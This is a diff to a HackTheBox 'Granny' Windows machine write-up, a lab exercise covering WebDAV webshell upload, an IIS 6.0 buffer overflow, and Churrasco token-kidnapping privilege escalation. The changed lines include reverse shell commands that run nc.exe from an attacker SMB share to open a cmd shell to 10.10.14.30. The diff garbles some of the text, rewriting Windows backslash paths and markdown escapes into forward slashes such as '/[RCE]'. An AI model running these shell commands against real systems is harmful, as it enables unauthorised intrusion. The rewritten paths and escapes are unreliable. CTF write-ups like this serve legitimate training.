@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Granny HackTheBox Easy Windows machine writeup covering abusing PUT & MOVE
   Methods - Uploading Aspx WebShell, Microsoft IIS 6.0 - WebDAV
@@ -32,8 +32,8 @@ layout:
 **Skills:**
 
 * Abusing PUT & MOVE Methods - Uploading Aspx WebShell
-* Microsoft IIS 6.0 - WebDAV 'ScStoragePathFromUrl' Remote Buffer Overflow \[RCE]
-* Token Kidnapping - Churrasco \[Privilege Escalation]
+* Microsoft IIS 6.0 - WebDAV 'ScStoragePathFromUrl' Remote Buffer Overflow /[RCE]
+* Token Kidnapping - Churrasco /[Privilege Escalation]
 {% endhint %}
 
 ## Recognition
@@ -167,7 +167,7 @@ sudo rlwrap nc -nvlp 443
 Run reverse shell command from WebShell:
 
 ```bash
-\\10.10.14.30\smbFolder\nc.exe -e cmd 10.10.14.30 443
+//10.10.14.30/smbFolder/nc.exe -e cmd 10.10.14.30 443
 ```
 
 <figure><img src="../../../.gitbook/assets/image (885).png" alt=""><figcaption></figcaption></figure>
@@ -192,7 +192,7 @@ To circumvent this limitation, we will use the **churrasco.exe** tool.
 
 {% embed url="https://github.com/Re4son/Churrasco/raw/master/churrasco.exe" %}
 
-\*\* Windows File Transfer (SMB)\*\*
+/*/* Windows File Transfer (SMB)/*/*
 
 > We use **smbserver.py** to share a directory containing the exploit file 40627.exe This file is then copied to the target machine.
 
@@ -203,13 +203,13 @@ smbserver.py share $(pwd) -smb2support
 From the target machine, we copied the malicious file using the SMB command:
 
 ```bash
-copy \\10.10.14.30\share\churrasco.exe churrasco.exe
+copy //10.10.14.30/share/churrasco.exe churrasco.exe
 ```
 
 We can then execute any command with this binary, for example:
 
 ```powershell
-.\churrasco.exe "whoami"
+./churrasco.exe "whoami"
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2663).png" alt="" width="563"><figcaption></figcaption></figure>
@@ -231,7 +231,7 @@ smbserver.py share $(pwd) -smb2support
 Finally, we execute the reverse shell with the following command:
 
 ```bash
-.\churrasco.exe "\\10.10.14.30\share\nc.exe -e cmd 10.10.14.30 443"
+./churrasco.exe "//10.10.14.30/share/nc.exe -e cmd 10.10.14.30 443"
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2664).png" alt=""><figcaption></figcaption></figure>
